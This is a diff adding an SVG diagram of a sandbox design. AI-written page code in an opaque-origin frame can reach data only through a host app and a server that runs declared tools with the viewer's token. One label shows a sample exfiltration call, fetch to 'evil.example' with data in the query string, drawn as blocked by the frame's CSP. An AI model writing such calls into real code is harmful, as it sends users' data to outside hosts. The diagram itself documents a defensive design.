@@ -1,0 +1,53 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 960 260" role="img" aria-label="A live call goes from the page frame by postMessage to the host app, by HTTPS to the server, which runs the declared tool as the viewer. Direct network from the frame is blocked.">
+<style>
+.t{font:600 16px system-ui,-apple-system,"Segoe UI",Helvetica,Arial,sans-serif;fill:#1f3a52}
+.s{font:13px system-ui,-apple-system,"Segoe UI",Helvetica,Arial,sans-serif;fill:#4d6a84}
+.m{font:12.5px ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;fill:#4d6a84}
+.r{fill:#b5443f}
+.card{fill:#fbfaf7;stroke:#e3ded5;stroke-width:1}
+.box{fill:#eef4fa;stroke:#7aa3c4;stroke-width:1.5}
+.inner{fill:#ffffff;stroke:#9bbbd5;stroke-width:1.2}
+.sand{fill:none;stroke:#7aa3c4;stroke-width:1.5;stroke-dasharray:6 5}
+.bad{fill:#fbeeed;stroke:#c9716c;stroke-width:1.5}
+.ln{stroke:#5f86a8;stroke-width:1.6;fill:none}
+.no{stroke:#b5443f;stroke-width:1.6;fill:none}
+.ah{fill:#5f86a8}.ahr{fill:#b5443f}
+</style>
+<defs>
+<marker id="a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path class="ah" d="M0,0 L10,5 L0,10 z"/></marker>
+<marker id="ar" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path class="ahr" d="M0,0 L10,5 L0,10 z"/></marker>
+</defs>
+<rect x="1" y="1" width="958" height="258" rx="14" class="card"/>
+<rect x="20" y="40" width="180" height="110" rx="10" class="box"/>
+<text x="110" y="70" class="t" text-anchor="middle">Page frame</text>
+<text x="110" y="94" class="s" text-anchor="middle">AI-written HTML + JS</text>
+<text x="110" y="113" class="s" text-anchor="middle">opaque origin</text>
+<text x="110" y="132" class="m" text-anchor="middle">connect-src 'none'</text>
+
+<rect x="300" y="40" width="150" height="110" rx="10" class="box"/>
+<text x="375" y="70" class="t" text-anchor="middle">Host app</text>
+<text x="375" y="94" class="s" text-anchor="middle">the only way out</text>
+<text x="375" y="113" class="s" text-anchor="middle">checks each message</text>
+
+<rect x="550" y="40" width="200" height="110" rx="10" class="box"/>
+<text x="650" y="70" class="t" text-anchor="middle">Server</text>
+<text x="650" y="94" class="s" text-anchor="middle">declared tool? (max 12)</text>
+<text x="650" y="113" class="s" text-anchor="middle">runs as the viewer,</text>
+<text x="650" y="132" class="s" text-anchor="middle">with their own token</text>
+
+<rect x="830" y="40" width="110" height="110" rx="10" class="box"/>
+<text x="885" y="70" class="t" text-anchor="middle">Tool</text>
+<text x="885" y="94" class="s" text-anchor="middle">only data the</text>
+<text x="885" y="113" class="s" text-anchor="middle">viewer can see</text>
+
+<line x1="204" y1="95" x2="296" y2="95" class="ln" marker-start="url(#a)" marker-end="url(#a)"/>
+<text x="250" y="83" class="m" text-anchor="middle">postMessage</text>
+<line x1="454" y1="95" x2="546" y2="95" class="ln" marker-start="url(#a)" marker-end="url(#a)"/>
+<text x="500" y="83" class="m" text-anchor="middle">HTTPS</text>
+<line x1="754" y1="95" x2="826" y2="95" class="ln" marker-start="url(#a)" marker-end="url(#a)"/>
+
+<line x1="110" y1="154" x2="110" y2="225" class="no" stroke-dasharray="5 4" marker-end="url(#ar)"/>
+<path d="M100,180 L120,200 M120,180 L100,200" class="no" stroke-width="2.2"/>
+<text x="132" y="196" class="m r">fetch("https://evil.example/?d=…")</text>
+<text x="132" y="216" class="s r">blocked by the frame's CSP, whatever the script says</text>
+</svg>
